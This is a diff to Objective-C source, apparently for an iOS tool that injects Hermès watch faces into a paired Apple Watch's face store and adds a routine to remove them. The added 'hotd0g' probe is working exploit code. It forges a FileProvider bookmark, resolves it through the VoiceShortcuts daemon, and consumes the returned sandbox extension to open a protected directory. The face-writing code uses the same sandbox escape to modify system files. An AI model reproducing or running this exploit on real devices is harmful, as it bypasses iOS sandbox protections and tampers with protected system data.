@@ -29,6 +29,13 @@
 // below obtains a sandbox extension for a mobile-owned directory inode.
 
 static NSString *const kHFSRoot = @"/private/var/mobile/Library/NanoTimeKit";
+static NSString *const kHFSHermes2025UUID = @"F2F3F4F5-2222-4333-8444-555555555555";
+static NSString *const kHFSHermes2026UUID = @"F1F2F3F4-1111-4222-8333-444444444444";
+static NSString *const kHFSLastNonHermesUUIDKey = @"HFSLastNonHermesUUID";
+
+static BOOL HFSIsHermesFaceUUID(NSString *uuid) {
+    return [uuid isEqualToString:kHFSHermes2025UUID] || [uuid isEqualToString:kHFSHermes2026UUID];
+}
 
 @protocol HFSVoiceShortcuts <NSObject>
 - (void)resolveBookmarkData:(NSData *)data completion:(void (^)(id wrapper, NSData *bookmark, NSError *error))completion;
@@ -538,16 +545,16 @@ static NSString *HFSEnableAllHermesFacesImpl(void) {
         }
 
         NSArray<NSDictionary *> *faces = @[
-            @{@"uuid": @"F1F2F3F4-1111-4222-8333-444444444444",
+            @{@"uuid": kHFSHermes2026UUID,
               @"name": @"Hermès – Fathom and Wonder (2026)",
               @"json": @"{\"bundle id\":\"com.apple.NTKHermes2026FaceBundle\",\"analytics id\":\"hermes2026\",\"face type\":\"bundle\",\"forMigration\":true,\"version\":4}"},
-            @{@"uuid": @"F2F3F4F5-2222-4333-8444-555555555555",
+            @{@"uuid": kHFSHermes2025UUID,
               @"name": @"Hermès – Faubourg Party (2025)",
               @"json": @"{\"bundle id\":\"com.apple.NTKHermes2025FaceBundle\",\"analytics id\":\"hermes2025\",\"face type\":\"bundle\",\"forMigration\":true,\"version\":4}"},
         ];
         // Hermès 2026 crashes ClockFace on watchOS 27.3 (Smart Stack /
         // CLKUIAnalogTimeViewConfiguration), so default to the stable 2025 face.
-        NSString *targetUUID = @"F2F3F4F5-2222-4333-8444-555555555555";
+        NSString *targetUUID = kHFSHermes2025UUID;
         NSString *overrideUUID = [[NSUserDefaults standardUserDefaults] stringForKey:@"HFSSelectUUID"];
         if (overrideUUID.length) targetUUID = overrideUUID;
 
@@ -565,6 +572,11 @@ static NSString *HFSEnableAllHermesFacesImpl(void) {
         long statusSeq = [status[@"sequence-id"] respondsToSelector:@selector(longValue)] ? [status[@"sequence-id"] longValue] : 0;
         NSString *curSelected = [NSString stringWithContentsOfFile:[libBase stringByAppendingPathComponent:@"selected-uuid.string"] encoding:NSUTF8StringEncoding error:nil];
         HFSLog(@"manifest=%lu seq=%ld statusSeq=%ld selected=%@", (unsigned long)manifest.count, seq, statusSeq, curSelected);
+        // Remember the face that was active before we switch to Hermès so the
+        // disable action can restore it without guessing.
+        if (curSelected.length && !HFSIsHermesFaceUUID(curSelected)) {
+            [[NSUserDefaults standardUserDefaults] setObject:curSelected forKey:kHFSLastNonHermesUUIDKey];
+        }
 
         NSMutableArray<NSDictionary *> *added = [NSMutableArray array];
         BOOL manifestDirty = NO;
@@ -663,4 +675,280 @@ const char *HFSEnableAllHermesFacesUTF8(void) {
     NSString *result = HFSEnableAllHermesFacesImpl();
     HFSLog(@"result: %@", result);
     return strdup(result.UTF8String ?: "Unknown error");
+}
+
+#pragma mark - Disable forced Hermès faces
+
+static BOOL HFSManifestHasUUID(NSArray *manifest, NSString *uuid) {
+    if (!uuid.length) return NO;
+    for (id entry in manifest) {
+        if ([entry isKindOfClass:[NSDictionary class]] && [entry[@"uuid"] isEqual:uuid]) return YES;
+    }
+    return NO;
+}
+
+// Return YES when a queued sync message would install or select one of the
+// forced Hermès faces. SelectFace payloads are the raw UTF-8 UUID of the target.
+static BOOL HFSMessageTargetsHermesFace(NSDictionary *message, NSString *msgPayloads) {
+    if (![message isKindOfClass:[NSDictionary class]]) return NO;
+    if (HFSIsHermesFaceUUID(message[@"face-uuid"])) return YES;
+    NSNumber *type = message[@"message-type"];
+    if ([type integerValue] == 4) {
+        NSString *pid = message[@"payload-id"];
+        if (![pid isKindOfClass:[NSString class]] || !pid.length) return NO;
+        NSString *path = [msgPayloads stringByAppendingPathComponent:[pid stringByAppendingPathExtension:@"data"]];
+        NSData *data = [NSData dataWithContentsOfFile:path];
+        if (!data.length) return NO;
+        NSString *uuid = [[NSString alloc] initWithData:data encoding:NSUTF8StringEncoding];
+        uuid = [uuid stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+        return HFSIsHermesFaceUUID(uuid);
+    }
+    return NO;
+}
+
+static NSString *HFSDisableAllHermesFacesImpl(void) {
+    @autoreleasepool {
+        gHFSFacesDidChange = NO;
+        HFSLog(@"=== disable forced Hermès faces ===");
+        NSString *connectErr = nil;
+        if (!HFSConnect(&connectErr)) {
+            return connectErr ?: @"Could not connect to the system bookmark service.";
+        }
+        NSString *perDeviceStores = [kHFSRoot stringByAppendingPathComponent:@"CollectionStores/PerDeviceStores"];
+        if (!HFSGrantPath(perDeviceStores)) {
+            return @"Could not open the NanoTimeKit face store on this iPhone.";
+        }
+        NSString *watchUUID = HFSFindWatchUUID(perDeviceStores);
+        if (!watchUUID) {
+            return @"No paired Apple Watch face store was found.";
+        }
+        NSString *libBase = [[perDeviceStores stringByAppendingPathComponent:watchUUID] stringByAppendingPathComponent:@"LibraryFaces"];
+        NSString *syncDir = [[kHFSRoot stringByAppendingPathComponent:@"Sync"] stringByAppendingPathComponent:watchUUID];
+        NSString *msgPayloads = [[kHFSRoot stringByAppendingPathComponent:@"Sync"] stringByAppendingPathComponent:@"MessagePayloads"];
+        BOOL gLib = HFSGrantPath(libBase);
+        BOOL gSync = HFSGrantPath(syncDir);
+        BOOL gPayloads = HFSGrantPath(msgPayloads);
+        HFSLog(@"watchUUID=%@ lib=%d sync=%d payloads=%d", watchUUID, gLib, gSync, gPayloads);
+        if (!gLib || !gSync || !gPayloads) {
+            return [NSString stringWithFormat:@"Could not open the watch face store (lib=%d sync=%d payloads=%d).", gLib, gSync, gPayloads];
+        }
+
+        NSString *manifestPath = [libBase stringByAppendingPathComponent:@"manifest.plist"];
+        NSData *md = [NSData dataWithContentsOfFile:manifestPath];
+        NSMutableArray *manifest = md.length ? [[NSPropertyListSerialization propertyListWithData:md options:NSPropertyListMutableContainers format:NULL error:nil] mutableCopy] : nil;
+        if (![manifest isKindOfClass:[NSMutableArray class]]) {
+            HFSLog(@"manifest read failed path=%@ errno=%d", manifestPath, errno);
+            return @"Could not read the watch face library manifest.";
+        }
+        NSString *seqPath = [libBase stringByAppendingPathComponent:@"sequence-id.string"];
+        long seq = [[NSString stringWithContentsOfFile:seqPath encoding:NSUTF8StringEncoding error:nil] longLongValue];
+        if (seq <= 0) seq = 1;
+        NSString *selectedPath = [libBase stringByAppendingPathComponent:@"selected-uuid.string"];
+        NSString *curSelected = [NSString stringWithContentsOfFile:selectedPath encoding:NSUTF8StringEncoding error:nil];
+        HFSLog(@"manifest=%lu seq=%ld selected=%@", (unsigned long)manifest.count, seq, curSelected);
+
+        NSMutableArray *kept = [NSMutableArray array];
+        NSMutableArray<NSString *> *removedUUIDs = [NSMutableArray array];
+        for (id entry in manifest) {
+            if ([entry isKindOfClass:[NSDictionary class]] && HFSIsHermesFaceUUID(entry[@"uuid"])) {
+                NSString *uuid = entry[@"uuid"];
+                if (![removedUUIDs containsObject:uuid]) [removedUUIDs addObject:uuid];
+            } else {
+                [kept addObject:entry];
+            }
+        }
+
+        NSUserDefaults *defs = [NSUserDefaults standardUserDefaults];
+        NSString *saved = [defs stringForKey:kHFSLastNonHermesUUIDKey];
+        NSString *safeUUID = nil;
+        if (saved.length && !HFSIsHermesFaceUUID(saved) && HFSManifestHasUUID(kept, saved)) {
+            safeUUID = saved;
+        } else if (curSelected.length && !HFSIsHermesFaceUUID(curSelected) && HFSManifestHasUUID(kept, curSelected)) {
+            safeUUID = curSelected;
+        } else {
+            for (id entry in kept) {
+                if ([entry isKindOfClass:[NSDictionary class]] &&
+                    [entry[@"uuid"] isKindOfClass:[NSString class]] &&
+                    !HFSIsHermesFaceUUID(entry[@"uuid"])) {
+                    safeUUID = entry[@"uuid"];
+                    break;
+                }
+            }
+        }
+        BOOL selectionChange = safeUUID.length && ![curSelected isEqualToString:safeUUID];
+        BOOL changed = removedUUIDs.count > 0 || selectionChange;
+        if (!changed) {
+            HFSLog(@"nothing to disable (removed=0 selected=%@)", curSelected);
+            return [NSString stringWithFormat:@"No forced Hermès faces were found in the phone face store.\nSelected: %@\nIf the watch is stuck, change to another face in the Apple Watch app.", curSelected ?: @"(unknown)"];
+        }
+
+        NSFileManager *fm = [NSFileManager defaultManager];
+        NSString *facesDir = [libBase stringByAppendingPathComponent:@"Faces"];
+        for (NSString *uuid in removedUUIDs) {
+            NSString *faceDir = [facesDir stringByAppendingPathComponent:uuid];
+            if ([fm fileExistsAtPath:faceDir]) {
+                NSError *removeErr = nil;
+                if ([fm removeItemAtPath:faceDir error:&removeErr]) {
+                    HFSLog(@"removed face dir %@", uuid);
+                } else {
+                    HFSLog(@"remove face dir %@ failed: %@", uuid, removeErr);
+                }
+            }
+        }
+
+        NSMutableArray<NSString *> *problems = [NSMutableArray array];
+        NSString *outgoingPath = [syncDir stringByAppendingPathComponent:@"outgoing-messages.plist"];
+        NSMutableArray<NSDictionary *> *msgs = [NSMutableArray array];
+        NSData *oldOut = [NSData dataWithContentsOfFile:outgoingPath];
+        NSUInteger dropped = 0;
+        if (oldOut.length) {
+            id old = [NSPropertyListSerialization propertyListWithData:oldOut options:NSPropertyListMutableContainers format:NULL error:nil];
+            if ([old isKindOfClass:[NSArray class]]) {
+                for (id message in (NSArray *)old) {
+                    if (HFSMessageTargetsHermesFace(message, msgPayloads)) {
+                        dropped += 1;
+                        HFSLog(@"dropped queued Hermès message: %@", message);
+                        continue;
+                    }
+                    if ([message isKindOfClass:[NSDictionary class]]) [msgs addObject:message];
+                }
+            }
+        }
+
+        NSUInteger queuedSelect = 0;
+        if (safeUUID.length) {
+            NSData *selData = HFSSelectFacePayload(safeUUID);
+            if (selData.length) {
+                NSString *spid = [[NSUUID UUID] UUIDString];
+                if (!HFSWriteFile([msgPayloads stringByAppendingPathComponent:[spid stringByAppendingPathExtension:@"data"]], selData)) {
+                    [problems addObject:@"SelectFace payload write failed"];
+                } else {
+                    [msgs addObject:@{@"message-type": @4, @"payload-id": spid}];
+                    queuedSelect = 1;
+                }
+            } else {
+                [problems addObject:@"invalid safe face UUID"];
+            }
+        } else {
+            [problems addObject:@"no non-Hermès face found to select"];
+        }
+
+        seq += 1;
+        gHFSFacesDidChange = YES;
+        NSString *seqStr = [NSString stringWithFormat:@"%ld", seq];
+        NSData *nm = [NSPropertyListSerialization dataWithPropertyList:kept format:NSPropertyListXMLFormat_v1_0 options:0 error:nil];
+        if (!HFSWriteFile(manifestPath, nm)) [problems addObject:@"manifest write failed"];
+        HFSWriteFile(seqPath, [seqStr dataUsingEncoding:NSUTF8StringEncoding]);
+        if (safeUUID.length) {
+            if (!HFSWriteFile(selectedPath, [safeUUID dataUsingEncoding:NSUTF8StringEncoding])) {
+                [problems addObject:@"selected-uuid write failed"];
+            }
+            HFSWriteFile([libBase stringByAppendingPathComponent:@"selected-uuid-sequence-id.string"], [seqStr dataUsingEncoding:NSUTF8StringEncoding]);
+        }
+        NSData *outData = [NSPropertyListSerialization dataWithPropertyList:msgs format:NSPropertyListXMLFormat_v1_0 options:0 error:nil];
+        BOOL ow = HFSWriteFile(outgoingPath, outData);
+        if (!ow) [problems addObject:@"outgoing queue write failed"];
+        HFSLog(@"removed=%lu droppedMsgs=%lu seq=%ld selected=%@ queuedSelect=%lu totalMsgs=%lu outgoingWrite=%d problems=%@",
+               (unsigned long)removedUUIDs.count, (unsigned long)dropped, seq, safeUUID,
+               (unsigned long)queuedSelect, (unsigned long)msgs.count, ow, problems);
+
+        NSMutableString *result = [NSMutableString stringWithFormat:
+            @"Hermès faces disabled (%lu removed, store sequence %ld).\nSelected: %@\nSelectFace queued: %@\nPending Hermès messages dropped: %lu\n\nNext: restart nanotimekitcompaniond (scripts/reload_nanotimekitcompaniond.sh <iPhone-UDID>) or reboot the iPhone, then keep the watch near and unlocked. If the watch still shows the Hermès face, change to another face in the Apple Watch app.",
+            (unsigned long)removedUUIDs.count, seq, safeUUID ?: @"(none)",
+            queuedSelect ? @"yes" : @"no", (unsigned long)dropped];
+        if (problems.count) [result appendFormat:@"\nWarnings: %@", [problems componentsJoinedByString:@"; "]];
+        return result;
+    }
+}
+
+const char *HFSDisableAllHermesFacesUTF8(void) {
+    NSString *result = HFSDisableAllHermesFacesImpl();
+    HFSLog(@"result: %@", result);
+    return strdup(result.UTF8String ?: "Unknown error");
+}
+
+#pragma mark - hotd0g vulnerability probe
+
+static int gHFSProbeResult = -1;
+static NSString *gHFSProbeReport = nil;
+static int64_t (*gHFSReleaseHandle)(int64_t) = NULL;
+
+// Runtime test of the actual hotd0g primitive rather than an OS-version guess:
+// connect to VoiceShortcuts, forge a LocalStorage fid= bookmark for a path the
+// app cannot normally open, resolve it through the daemon, consume the returned
+// scope, verify the directory opens, then release the probe token.
+int HFSHotd0gProbe(void) {
+    @autoreleasepool {
+        HFSLog(@"=== hotd0g vulnerability probe ===");
+        void (^fail)(NSString *) = ^(NSString *reason) {
+            gHFSProbeResult = 0;
+            gHFSProbeReport = [reason copy];
+            HFSLog(@"probe unavailable: %@", reason);
+        };
+        NSString *connectErr = nil;
+        if (!HFSConnect(&connectErr)) {
+            fail(connectErr ?: @"Could not connect to the VoiceShortcuts bookmark service.");
+            return 0;
+        }
+        if (!gHFSBlob.length || !gHFSCarrierBookmark.length) {
+            fail(@"No FileProvider carrier bookmark is available.");
+            return 0;
+        }
+
+        NSString *testPath = @"/private/var/mobile/Library";
+        struct stat st = {0};
+        if (lstat(testPath.fileSystemRepresentation, &st) != 0) {
+            fail(@"The hotd0g test path is not reachable on this device.");
+            return 0;
+        }
+        NSString *fpid = [NSString stringWithFormat:
+            @"fp:/%@/com.apple.FileProvider.LocalStorage//fid=%llu",
+            gHFSBlob, (unsigned long long)st.st_ino];
+        NSData *forged = HFSBRebuild(gHFSCarrierBookmark, 0x2070,
+            [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+        if (!forged) {
+            fail(@"Could not build the forged bookmark.");
+            return 0;
+        }
+        NSString *resolved = nil;
+        NSString *resolveErr = nil;
+        NSData *scope = HFSResolveBookmark(forged, &resolved, &resolveErr);
+        if (!scope.length) {
+            fail([NSString stringWithFormat:@"Forged bookmark was rejected (%@).",
+                  resolveErr ?: @"no scope token"]);
+            return 0;
+        }
+        if (!gHFSConsume) {
+            fail(@"sandbox_extension_consume is unavailable.");
+            return 0;
+        }
+        NSMutableData *z = [scope mutableCopy];
+        char nul = 0;
+        [z appendBytes:&nul length:1];
+        int64_t handle = gHFSConsume((const char *)z.bytes);
+        if (handle < 0) {
+            fail(@"sandbox_extension_consume rejected the returned token.");
+            return 0;
+        }
+        if (!gHFSReleaseHandle) {
+            gHFSReleaseHandle = (int64_t (*)(int64_t))dlsym(RTLD_DEFAULT, "sandbox_extension_release");
+        }
+        DIR *dir = opendir(testPath.fileSystemRepresentation);
+        BOOL accessible = dir != NULL;
+        if (dir) closedir(dir);
+        if (gHFSReleaseHandle) gHFSReleaseHandle(handle);
+        if (accessible) {
+            gHFSProbeResult = 1;
+            gHFSProbeReport = [NSString stringWithFormat:
+                @"hotd0g forged-bookmark test succeeded (%@).", resolved ?: testPath];
+            HFSLog(@"probe available: %@", gHFSProbeReport);
+            return 1;
+        }
+        fail(@"A scope was returned, but the test directory could not be opened.");
+        return 0;
+    }
+}
+
+const char *HFSHotd0gProbeReport(void) {
+    return gHFSProbeReport.UTF8String ?: "";
 }
